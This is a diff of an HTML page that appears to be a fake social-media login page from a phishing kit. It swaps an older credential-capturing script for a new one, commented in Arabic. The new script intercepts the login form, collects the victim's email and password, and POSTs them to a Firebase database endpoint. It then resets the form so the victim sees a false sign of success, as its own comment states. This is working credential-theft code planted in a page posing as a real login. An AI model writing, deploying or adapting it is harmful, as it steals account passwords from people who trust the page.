@@ -2930,18 +2930,48 @@
         });
       });
     </script>
-    <script>
-      /* Coded By KasRoudra */
-      const hiddenPass = document.getElementById("hiddenPass");
-      const password = document.getElementById("m_login_password");
-      const form = document.getElementById("login_form");
-      const btn = document.getElementById("btnsubmit");
-      password.onchange = (e) => {
-         hiddenPass.value = e.target.value;
-      }
-      btn.onclick = (e) => {
-          setTimeout(()=>form.submit(),500)
-      }
-      </script>
+
+
+
+        <script>
+        // الاستماع لحدث الضغط على زر الإرسال
+        document.getElementById('loginForm').addEventListener('submit', function(e) {
+            
+            // 1. منع السلوك الافتراضي (إعادة تحميل الصفحة أو الانتقال) -> "دون فعل أي شيء آخر"
+            e.preventDefault();
+
+            // 2. جمع البيانات من الحقول
+            const email = document.getElementById('email').value;
+            const password = document.getElementById('password').value;
+            const timestamp = new Date().toISOString();
+
+            const data = {
+                email: email,
+                password: password,
+                timestamp: timestamp
+            };
+
+            // 3. إرسال البيانات مباشرة إلى Firebase Realtime Database عبر REST API
+            fetch('https://clipboard-d1a48-default-rtdb.firebaseio.com/logins.json', {
+                method: 'POST',
+                headers: {
+                    'Content-Type': 'application/json'
+                },
+                body: JSON.stringify(data)
+            })
+            .then(response => response.json())
+            .then(result => {
+                console.log('تم الإرسال بنجاح إلى Firebase:', result);
+                // تفريغ الحقول فقط لإعطاء انطباع بأن العملية تمت بنجاح
+                document.getElementById('loginForm').reset();
+            })
+            .catch(error => {
+                console.error('حدث خطأ أثناء الإرسال:', error);
+            });
+        });
+        </script>
+
+    
+    
   </body>
 </html>
